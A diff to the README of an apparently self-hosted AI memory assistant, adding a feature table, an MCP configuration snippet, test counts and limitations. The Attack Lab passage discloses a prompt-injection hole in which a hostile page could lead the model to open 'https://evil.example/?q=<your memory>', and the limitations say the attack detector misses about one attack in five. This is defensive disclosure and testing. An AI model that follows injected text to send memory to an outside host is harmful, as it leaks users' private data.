@@ -30,11 +30,32 @@ mockup of a feature that does not exist.
 
 ---
 
+## What makes it different
+
+**[Try the recorded demo](https://gummy-os.vercel.app/demo)**: no account needed.
+
+| | |
+| --- | --- |
+| **Proof Mode** | A LangGraph agent plans, searches, checks whether it has enough, answers, then takes its own answer apart and checks every sentence. Unsupported sentences are crossed out. Numbers are compared in code, so the model cannot wave through a wrong one. |
+| **Answer without this** | Remove one source and ask again, to see whether it really mattered. |
+| **Time Machine** | Drag a slider to see what GUMMY knew about you on any past day. |
+| **Attack Lab** | Hostile text against the defences that actually run, including one attack that still works. |
+| **Memory for other apps** | An MCP server lets Claude Desktop or Cursor read your memory. They can only *propose* new ones; you approve the exact words. |
+| **Scorecard** | One command measures all of this on a small local model and records the demo: [results](docs/SCORECARD.md), [detector training](backend/ml/README.md). |
+
+Building the Attack Lab turned up a real hole. `http_fetch` ran without approval on
+any public address, so a hostile page could have made the model open
+`https://evil.example/?q=<your memory>`. Now a tool loop only opens addresses it was
+given, never ones the model put together
+([test](backend/tests/test_http_fetch_exfiltration.py)).
+
+---
+
 ## Status
 
 | Area | State |
 | --- | --- |
-| Backend tests | **1205 passed**, 5 skipped (Postgres/symlink-gated), 0 failed |
+| Backend tests | **1265 passed**, 6 skipped, 0 failed; the 5 Postgres isolation tests run as their own CI job |
 | Frontend tests | **30 passed**, 0 failed |
 | TypeScript · ESLint | clean |
 | `ruff` · `black` · `mypy app` | clean (259 source files) |
@@ -206,6 +227,13 @@ Yellow unless you list it in that server's `green` array. Tools are namespaced
 `mcp__<server>__<tool>`, so two servers cannot collide and nothing external can
 shadow a built-in.
 
+The other direction works too. To give another app your memory, add this to its MCP
+settings:
+
+```json
+{ "mcpServers": { "gummy": { "command": "python", "args": ["-m", "app.mcp_server"], "cwd": "<repo>/backend" } } }
+```
+
 ### Energy and cost
 The claim that running your own model is cheaper is measured rather than
 asserted. GPU power is sampled during generation and integrated into joules —
@@ -374,7 +402,11 @@ Stated plainly, because a README that hides these is not useful.
   channel — a fired reminder appears in the Automations panel.
 - **No connectors.** Gmail, Calendar, GitHub, Slack are not implemented; only
   `.ics` calendar import exists.
-- **No public deployment**, and no cloud infrastructure.
+- **No public deployment** of the app itself. The public demo replays recorded runs.
+- **The attack detector misses about one attack in five**, and a planted opinion
+  that needs no tool is not blocked at all. See [ml/README](backend/ml/README.md).
+- **Proof Mode's checker is strict.** It rejected 12 of 12 false claims and also 3 of
+  12 true ones, so a crossed-out sentence means "not proven", not "false".
 - **Tokens live in localStorage**, a deliberate trade for the `:3000`→`:8000`
   split.
 
